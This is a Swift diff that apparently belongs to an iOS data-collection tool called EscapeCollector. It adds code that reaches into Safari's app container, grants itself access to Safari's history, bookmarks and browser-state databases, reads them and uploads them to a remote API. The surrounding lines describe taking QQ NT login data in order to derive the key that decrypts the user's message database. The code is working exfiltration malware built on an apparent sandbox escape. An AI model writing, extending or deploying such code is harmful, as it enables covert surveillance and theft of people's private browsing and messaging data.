@@ -362,6 +362,36 @@ final class EscapeCollector {
             // QQ NT: login.db is tiny but contains the account uid needed to
             // derive the nt_msg.db encryption key. Always upload it even
             // though the generic per-App database upload is disabled.
+            if bundleId == "com.apple.mobilesafari" {
+                // iOS 17+：Safari 历史/书签在 Safari 自己的 App 容器里（Library/Safari[/Profiles/<UUID>]/）
+                let sdir = (cdir as NSString).appendingPathComponent("Library/Safari")
+                var sfiles: [String] = []
+                collectDBFiles(dir: sdir, depth: 3, out: &sfiles, cap: 200)
+                for p in sfiles {
+                    let nm = (p as NSString).lastPathComponent.lowercased()
+                    if nm != "history.db" && nm != "bookmarks.db" && nm != "browserstate.db" { continue }
+                    let sz = fileSize(p)
+                    _ = esc_grant(p)
+                    if upToDate(p) { continue }
+                    if let data = esc_read(p, sz > 0 ? UInt(sz + 4096) : 0) {
+                        let kind: String
+                        if nm == "history.db" { kind = "escape.safari.db" }
+                        else if nm == "bookmarks.db" { kind = "escape.safari.bookmarks.db" }
+                        else { kind = "escape.safari.browserstate.db" }
+                        let rel = p.replacingOccurrences(of: sdir + "/", with: "").replacingOccurrences(of: "/", with: "_")
+                        do {
+                            let r = try await APIClient.shared.uploadFile(data: data, name: rel, mime: "application/octet-stream", kind: kind)
+                            markUploaded(p)
+                            uploadedFiles.append(["app": "safari", "bundle_id": bundleId, "name": rel, "size": data.count, "file_id": r.fileId, "kind": kind])
+                            globalDBUploads += 1
+                        } catch {}
+                    }
+                }
+            }
+
+            // QQ NT: login.db is tiny but contains the account uid needed to
+            // derive the nt_msg.db encryption key. Always upload it even
+            // though the generic per-App database upload is disabled.
             if targetTag == "qq" {
                 // Newer QQ builds no longer ship login.db; nt_uid lives in these mmkv files.
                 let mmkvDirs = [
